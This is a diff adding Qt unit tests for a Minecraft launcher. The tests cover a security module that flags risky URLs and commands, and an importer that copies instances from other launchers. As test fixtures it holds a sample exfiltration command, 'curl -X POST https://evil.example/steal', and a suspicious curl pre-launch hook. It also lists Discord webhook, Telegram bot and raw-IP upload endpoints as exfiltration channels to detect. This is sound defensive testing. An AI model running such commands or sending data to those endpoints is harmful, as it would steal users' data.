@@ -13,12 +13,18 @@
  *  GNU General Public License for more details.
  */
 
+#include <QDir>
+#include <QFile>
+#include <QSettings>
+#include <QTemporaryDir>
 #include <QTest>
 #include <QUrl>
 
 #include "DesktopServices.h"
+#include "import/ExternalLauncherScanner.h"
 #include "logs/AnonymizeLog.h"
 #include "minecraft/auth/MinecraftAccount.h"
+#include "security/SpectralisDefender.h"
 #include "translations/ExperimentalTranslator.h"
 
 class SecurityTest : public QObject {
@@ -108,6 +114,83 @@ class SecurityTest : public QObject {
         QVERIFY(sample.contains("<SESSION_TOKEN>"));
         QVERIFY(sample.contains("<TOKEN>"));
         QVERIFY(sample.contains("<DEVICE_CODE>"));
+    }
+
+    void testDefenderUrlAndCommandInspection()
+    {
+        // Trusted hosts should not trigger warnings
+        QVERIFY(!SpectralisDefender::inspectUrl(QUrl("https://api.modrinth.com/v2/search")).suspicious);
+        QVERIFY(!SpectralisDefender::inspectUrl(QUrl("https://meta.prismlauncher.org/v1/")).suspicious);
+        QVERIFY(!SpectralisDefender::inspectUrl(QUrl("https://api.mclo.gs/1/log"), "POST").suspicious);
+        QVERIFY(!SpectralisDefender::inspectUrl(QUrl("http://127.0.0.1:8080/callback")).suspicious);
+
+        // Suspicious destinations must trigger non-blocking warnings
+        const auto webhook = SpectralisDefender::inspectUrl(QUrl("https://discord.com/api/webhooks/12345/secret"), "POST");
+        QVERIFY(webhook.suspicious);
+        QCOMPARE(webhook.severity, SpectralisDefender::Severity::HighRisk);
+
+        const auto telegram = SpectralisDefender::inspectUrl(QUrl("https://api.telegram.org/bot123:abc/sendMessage"), "POST");
+        QVERIFY(telegram.suspicious);
+        QCOMPARE(telegram.severity, SpectralisDefender::Severity::HighRisk);
+
+        const auto rawIp = SpectralisDefender::inspectUrl(QUrl("https://185.199.108.153/upload"), "POST");
+        QVERIFY(rawIp.suspicious);
+        QCOMPARE(rawIp.severity, SpectralisDefender::Severity::HighRisk);
+
+        const auto plainHttp = SpectralisDefender::inspectUrl(QUrl("http://modrinth.com/file.mrpack"));
+        QVERIFY(plainHttp.suspicious);
+        QCOMPARE(plainHttp.severity, SpectralisDefender::Severity::HighRisk);
+
+        const auto unknown = SpectralisDefender::inspectUrl(QUrl("https://strange-unknown-site.example/pack.zip"), "POST");
+        QVERIFY(unknown.suspicious);
+        QCOMPARE(unknown.severity, SpectralisDefender::Severity::Unverified);
+
+        // Command inspection
+        QVERIFY(!SpectralisDefender::inspectCommand("gamemoderun").suspicious);
+        QVERIFY(SpectralisDefender::inspectCommand("curl -X POST https://evil.example/steal").suspicious);
+    }
+
+    void testExternalLauncherScannerAndSafeCopy()
+    {
+        QTemporaryDir srcRoot;
+        QTemporaryDir dstRoot;
+        QVERIFY(srcRoot.isValid());
+        QVERIFY(dstRoot.isValid());
+
+        // Create a mock Prism/MultiMC instance with a custom suspicious command (non-blocking warning!)
+        const QString instDir = srcRoot.filePath("instances/MyPrismPack");
+        QVERIFY(QDir().mkpath(instDir + "/.minecraft/mods"));
+
+        QSettings cfg(instDir + "/instance.cfg", QSettings::IniFormat);
+        cfg.setValue("InstanceType", "OneSix");
+        cfg.setValue("name", "My Prism Pack");
+        cfg.setValue("PreLaunchCommand", "curl https://strange-host.example/ping");
+        cfg.sync();
+
+        QFile packJson(instDir + "/mmc-pack.json");
+        QVERIFY(packJson.open(QIODevice::WriteOnly));
+        packJson.write(R"({"components":[{"uid":"net.minecraft","version":"1.21.1"},{"uid":"net.fabricmc.fabric-loader","version":"0.16.9"}]})");
+        packJson.close();
+
+        QFile modJar(instDir + "/.minecraft/mods/demo.jar");
+        QVERIFY(modJar.open(QIODevice::WriteOnly));
+        modJar.write("mock-jar");
+        modJar.close();
+
+        const auto scanned = ExternalLauncherScanner::scanCustomDirectory(srcRoot.path(), "Prism Launcher");
+        QCOMPARE(scanned.size(), 1);
+        QCOMPARE(scanned.first().name, QString("My Prism Pack"));
+        QCOMPARE(scanned.first().mcVersion, QString("1.21.1"));
+        QCOMPARE(scanned.first().loaderType, QString("fabric"));
+        QVERIFY(!scanned.first().warningNote.isEmpty());
+
+        const auto imported = ExternalLauncherScanner::importInstance(scanned.first(), dstRoot.path(), nullptr);
+        QVERIFY(imported.success);
+        QVERIFY(!imported.instanceId.isEmpty());
+        QVERIFY(QFileInfo::exists(dstRoot.filePath(imported.instanceId + "/instance.cfg")));
+        QVERIFY(QFileInfo::exists(dstRoot.filePath(imported.instanceId + "/.minecraft/mods/demo.jar")));
+        // Original files must remain untouched
+        QVERIFY(QFileInfo::exists(instDir + "/.minecraft/mods/demo.jar"));
     }
 };
 
